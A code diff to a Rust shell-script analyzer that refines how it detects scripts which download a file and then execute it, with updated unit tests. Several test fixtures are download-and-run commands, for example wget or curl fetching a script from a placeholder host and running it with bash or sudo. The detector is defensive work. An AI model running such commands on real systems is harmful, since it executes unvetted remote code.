@@ -135,22 +135,39 @@ fn unquoted(line: &str) -> String {
     out
 }
 
-/// The simple commands of one line, each as its words without quotes: split
-/// where the shell ends a command (`;`, `&&`, `||`, `|`, `&`, parentheses,
-/// backquotes and `$(`).
-fn simple_commands(line: &str) -> Vec<Vec<String>> {
+/// The simple commands of one line, each as its words without quotes and
+/// whether its first word is in command position: split where the shell ends
+/// a command (`;`, `&&`, `||`, `|`, `&`, parentheses, backquotes and `$(`).
+/// The words after a `)` or a closing backquote are the outer command's
+/// arguments, not a new command.
+fn simple_commands(line: &str) -> Vec<(bool, Vec<String>)> {
     static SPLIT: LazyLock<Regex> =
         LazyLock::new(|| Regex::new(r"&&|\|\||\$\(|[;|&()`]").expect("valid regex"));
-    SPLIT
-        .split(line)
-        .map(|c| {
-            c.split_whitespace()
-                .map(|w| w.replace(['"', '\''], ""))
-                .filter(|w| !w.is_empty())
-                .collect::<Vec<_>>()
-        })
-        .filter(|c| !c.is_empty())
-        .collect()
+    let words = |c: &str| {
+        c.split_whitespace()
+            .map(|w| w.replace(['"', '\''], ""))
+            .filter(|w| !w.is_empty())
+            .collect::<Vec<_>>()
+    };
+    let mut out = vec![];
+    let mut at = 0;
+    let mut position = true;
+    let mut backquotes = 0;
+    for m in SPLIT.find_iter(line) {
+        out.push((position, words(&line[at..m.start()])));
+        position = match m.as_str() {
+            ")" => false,
+            "`" => {
+                backquotes += 1;
+                backquotes % 2 == 1
+            }
+            _ => true,
+        };
+        at = m.end();
+    }
+    out.push((position, words(&line[at..])));
+    out.retain(|(_, c)| !c.is_empty());
+    out
 }
 
 /// A file name as the shell would find the same file: without a leading `./`.
@@ -272,8 +289,8 @@ pub fn analyze_content(content: &str) -> Report {
         }
         let bare = unquoted(&line);
         let mut runs_download = false;
-        for command in simple_commands(&bare) {
-            runs_download |= !saved.is_empty() && runs_saved(&command, &saved);
+        for (position, command) in simple_commands(&bare) {
+            runs_download |= position && !saved.is_empty() && runs_saved(&command, &saved);
             for name in saved_downloads(&command) {
                 saved.insert(same_file(&name).to_string());
             }
@@ -513,6 +530,9 @@ mod tests {
             "wget -qO setup.sh https://example.invalid/setup.sh && sudo bash ./setup.sh\n",
             "wget --output-document=setup.sh https://example.invalid/s\nsource setup.sh\n",
             "wget https://example.invalid/get/install.sh?v=2\nbash install.sh\n",
+            // Run inside a command substitution.
+            "curl -o tool https://example.invalid/tool\nv=$(./tool --version)\n",
+            "curl -o tool https://example.invalid/tool\nv=`./tool --version`\n",
         ] {
             assert!(fires(script, "shell.execute-download"), "{script}");
         }
@@ -525,6 +545,10 @@ mod tests {
             "curl -o x.sh https://example.invalid/x.sh\nbash -c 'echo x.sh'\n",
             // A bare name runs the program PATH finds, not the saved file.
             "wget https://example.invalid/tools/viewer\nviewer --help\n",
+            // After a command substitution ends, the words are the outer
+            // command's arguments, not a command.
+            "wget -O /tmp/info https://example.invalid/info\ngrep -q `hostname` /tmp/info\n",
+            "wget -O /tmp/info https://example.invalid/info\ngrep -q $(hostname) /tmp/info\n",
         ] {
             assert!(!fires(script, "shell.execute-download"), "{script}");
         }
